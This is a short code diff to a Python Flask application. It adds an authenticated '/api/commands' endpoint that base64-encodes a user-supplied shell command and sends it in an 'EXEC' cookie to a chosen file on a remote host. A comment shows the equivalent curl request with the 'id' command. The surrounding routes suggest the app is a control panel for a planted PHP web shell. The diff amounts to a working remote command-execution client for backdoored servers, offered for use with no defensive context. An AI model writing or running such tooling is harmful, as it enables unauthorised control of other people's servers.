@@ -312,6 +312,32 @@ def download_extension():
 def test_extension():
     return render_template('test_extension.html')
 
+
+@app.route('/api/commands', methods=["POST"])
+@login_required
+def send_commands():
+    # curl http://localhost/test.php -H "Cookie: EXEC=$(echo -n id | base64)
+    from base64 import b64encode
+    from requests import get
+
+    command = request.form.get("command")
+    host = request.form.get("host") # include protocol, ip, domain, port
+    if host[-1] == '/': host = host[:-1]
+    file = request.form.get("file")
+
+    try:
+        get(
+            f"{host}/{file}",
+            cookies={
+                "EXEC": b64encode(command.encode("utf-8")).decode("utf-8")
+            }
+        )
+    except Exception as e:
+        return {'status': 'Error', 'output': str(e)}, 404
+    
+    return {'status': 'Success', 'output':"Request sent"}
+
+
 @app.route('/api/restart-apache', methods=['POST'])
 @login_required
 def api_restart_apache():
